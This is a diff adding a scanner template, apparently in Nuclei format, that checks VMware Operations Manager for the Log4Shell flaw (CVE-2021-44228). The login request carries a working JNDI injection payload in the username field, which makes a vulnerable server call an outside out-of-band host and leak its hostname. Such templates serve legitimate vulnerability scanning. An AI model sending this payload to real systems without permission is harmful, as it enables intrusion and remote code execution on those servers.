@@ -1,0 +1,59 @@
+id: vmware-operation-manager-log4j-rce
+info:
+  name: VMware Operations Manager - Remote Code Execution (Apache Log4j)
+  severity: critical
+  tags:
+  - cve
+  - cve2021
+  - rce
+  - jndi
+  - log4j
+  - vmware
+  - kev
+  - oast
+  - vuln
+  cve: CVE-2021-44228
+requests:
+- raw:
+  - 'POST /ui/login.action HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Content-Type: application/x-www-form-urlencoded; charset=UTF-8
+
+    X-Requested-With: XMLHttpRequest
+
+    Origin: {{BaseURL}}
+
+    Referer: {{BaseURL}}/ui/login.action
+
+    Sec-Fetch-Dest: empty
+
+    Sec-Fetch-Mode: cors
+
+    Sec-Fetch-Site: same-origin
+
+
+    mainAction=login&userName=${jndi:ldap://${:-{{rand1}}}${:-{{rand2}}}.${hostName}.username.{{interactsh-url}}}&password=admin&authSourceId=localItem&authSourceName=Local%20Users&authSourceType=LOCAL&forceLogin=&timezone=330&languageCode=us
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: all
+    condition: or
+    words:
+    - dns
+  - type: word
+    part: header
+    condition: or
+    words:
+    - Path=/ui
+  - type: regex
+    part: all
+    condition: or
+    regex:
+    - \d{6}\.([a-zA-Z0-9\.\-]+)\.([a-z0-9]+)\.([a-z0-9]+)\.([a-z0-9]+)\.\w+
+fingerprint:
+  technologies:
+  - vmware
